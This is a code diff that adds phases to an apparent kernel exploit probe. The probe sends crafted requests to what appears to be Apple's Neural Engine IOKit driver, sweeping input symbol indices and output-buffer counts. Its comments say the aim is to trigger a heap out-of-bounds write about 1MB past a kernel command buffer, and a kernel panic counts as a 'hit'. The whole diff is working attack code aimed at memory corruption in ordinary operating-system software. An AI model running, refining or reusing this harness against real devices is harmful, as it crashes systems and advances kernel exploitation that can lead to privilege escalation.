@@ -3852,6 +3852,70 @@ static void ane_req_probe(void)
         }
         log_line("[i] anereq: sweep cnt=%d done sent=%d\n", cnts[ci], sent);
     }
+
+    // Phase 2: DISTINCT symbolIndex per buffer -> kernel slot counter
+    // (obj+0x522f4) climbs toward 0xff; memset chain at idx*0x1010 then
+    // writes ~1MB past the 1MB command buffer = heap OOB zeroing.
+    static const int dcnts[] = { 16, 64, 128, 200, 255 };
+    for (int ci = 0; ci < 5; ci++) {
+        int n = dcnts[ci];
+        memset(rq, 0, sizeof(*rq));
+        rq->programHandle = ph;
+        rq->total_OutputBuffers = 1;
+        rq->outputBufferSurfaceId[0] = inoutID;
+        rq->weightsBufferSurfaceId = wID;
+        rq->total_InputBuffers = n;
+        for (int k = 0; k < n; k++) {
+            rq->inputBufferSurfaceId[k] = inoutID;
+            rq->inputBufferSymbolIndex[k] = (char)k;   // 0..254 distinct
+        }
+        kern_return_t kr3 = IOConnectCallAsyncMethod(conn, 2, wake,
+            NULL, 0, NULL, 0, sin, sizeof(sin), NULL, NULL, NULL, NULL);
+        log_line("[i] anereq: distinct n=%d kr=%#x sent=%d\n", n, kr3, ++sent);
+        usleep(100000);
+    }
+
+    // Phase 3: distinct HIGH bytes (0x80-0xff) in case kernel reads u8
+    for (int ci = 0; ci < 3; ci++) {
+        int n = dcnts[ci + 2];
+        memset(rq, 0, sizeof(*rq));
+        rq->programHandle = ph;
+        rq->total_OutputBuffers = 1;
+        rq->outputBufferSurfaceId[0] = inoutID;
+        rq->weightsBufferSurfaceId = wID;
+        rq->total_InputBuffers = n;
+        for (int k = 0; k < n; k++) {
+            rq->inputBufferSurfaceId[k] = inoutID;
+            rq->inputBufferSymbolIndex[k] = (char)(0x80 | (k & 0x7f));
+        }
+        kern_return_t kr4 = IOConnectCallAsyncMethod(conn, 2, wake,
+            NULL, 0, NULL, 0, sin, sizeof(sin), NULL, NULL, NULL, NULL);
+        log_line("[i] anereq: distinctHi n=%d kr=%#x sent=%d\n", n, kr4, ++sent);
+        usleep(100000);
+    }
+
+    // Phase 4: many OUTPUT buffers - loop count [x26+0x14] may scale with these
+    static const int ocnts[] = { 4, 16, 64, 255 };
+    for (int ci = 0; ci < 4; ci++) {
+        int n = ocnts[ci];
+        memset(rq, 0, sizeof(*rq));
+        rq->programHandle = ph;
+        rq->total_OutputBuffers = n;
+        rq->weightsBufferSurfaceId = wID;
+        rq->total_InputBuffers = 2;
+        rq->inputBufferSurfaceId[0] = inoutID;
+        rq->inputBufferSurfaceId[1] = inoutID;
+        rq->inputBufferSymbolIndex[0] = 0;
+        rq->inputBufferSymbolIndex[1] = 1;
+        for (int k = 0; k < n && k < 255; k++) {
+            rq->outputBufferSurfaceId[k] = inoutID;
+            rq->OutputBuffers[k] = (char)k;
+        }
+        kern_return_t kr5 = IOConnectCallAsyncMethod(conn, 2, wake,
+            NULL, 0, NULL, 0, sin, sizeof(sin), NULL, NULL, NULL, NULL);
+        log_line("[i] anereq: outbufs n=%d kr=%#x sent=%d\n", n, kr5, ++sent);
+        usleep(100000);
+    }
     sum_line("anereq: sweep done sent=%d - PANIC=hit", sent);
     free(rq);
     IOServiceClose(conn);
